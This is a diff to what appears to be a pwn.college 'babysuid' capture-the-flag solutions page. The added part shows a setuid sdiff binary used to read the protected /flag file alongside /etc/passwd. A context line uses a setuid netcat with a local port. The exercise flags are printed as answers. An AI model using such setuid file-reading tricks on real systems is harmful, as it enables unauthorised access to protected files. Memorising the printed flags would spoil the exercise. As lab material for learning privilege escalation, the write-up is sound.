@@ -84,3 +84,11 @@ ctf@babysuid_nc:~$ /babysuid_nc.traditional -nv 127.0.0.1 4444
 # pwn_college{1c1332f3ac1ba0214831e8862cb94156dea8773b}
 ```
 </details>
+<details>
+  <summary><b>sdiff</b></summary>
+
+```bash
+ctf@babysuid_sdiff:~$ /babysuid_sdiff /flag /etc/passwd | grep -o pwn_college{.*}
+# pwn_college{618375deec468603a45a9c5fba20638e11aa9223}
+```
+</details>
